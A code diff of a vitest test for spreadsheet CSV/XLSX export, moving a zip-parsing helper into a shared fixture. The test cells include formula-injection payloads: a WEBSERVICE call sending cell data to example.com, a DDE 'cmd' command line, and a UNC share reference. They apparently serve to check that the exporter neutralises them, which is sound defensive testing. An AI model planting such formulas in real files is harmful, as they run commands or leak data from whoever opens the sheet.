@@ -1,7 +1,7 @@
-import { inflateRawSync } from "node:zlib";
 import { describe, expect, it } from "vitest";
 
 import type { SheetState, SheetTab } from "../../shared/sheet.ts";
+import { unzipText } from "../testing/zip-fixture.ts";
 import { EXPORT_TEXT_LIMIT, ExportTooBig, sheetCsv, sheetXlsx } from "./export.ts";
 import { sheetView } from "./outline.ts";
 
@@ -11,22 +11,10 @@ const tab = (id: string, name: string, cells: Record<string, string>): SheetTab 
 const sheet = (tabs: SheetTab[]): SheetState =>
   ({ id: "sht_0123456789abcdef", threadId: "t", title: "S", seq: 1, tabs, createdBy: by, createdAt: 0, updatedAt: 0 }) as unknown as SheetState;
 
-function unzip(data: Buffer): Record<string, string> {
-  const files: Record<string, string> = {};
-  let at = 0;
-  while (data.readUInt32LE(at) === 0x04034b50) {
-    const size = data.readUInt32LE(at + 18), nameLength = data.readUInt16LE(at + 26), extra = data.readUInt16LE(at + 28);
-    const start = at + 30 + nameLength + extra;
-    files[data.subarray(at + 30, at + 30 + nameLength).toString("utf8")] = inflateRawSync(data.subarray(start, start + size)).toString("utf8");
-    at = start + size;
-  }
-  return files;
-}
-
 describe("sheet exports", () => {
   it("writes live formulas only for what Sheets computes on its own tabs, and the rest as text", () => {
     const long = "A tab with a name longer than thirty-one";
-    const files = unzip(sheetXlsx(sheet([
+    const files = unzipText(sheetXlsx(sheet([
       tab("t1", "Sheet1", { A1: "2", B1: "=SUM(A1:A2)", C1: '=WEBSERVICE("http://example.com/?"&A1)', D1: "=cmd|'/C calc'!A0", E1: "='\\\\host\\share\\[x.xlsx]S'!A1", F1: `='${long}'!A1*2` }),
       tab("t2", long, { A1: "5" }),
     ])));
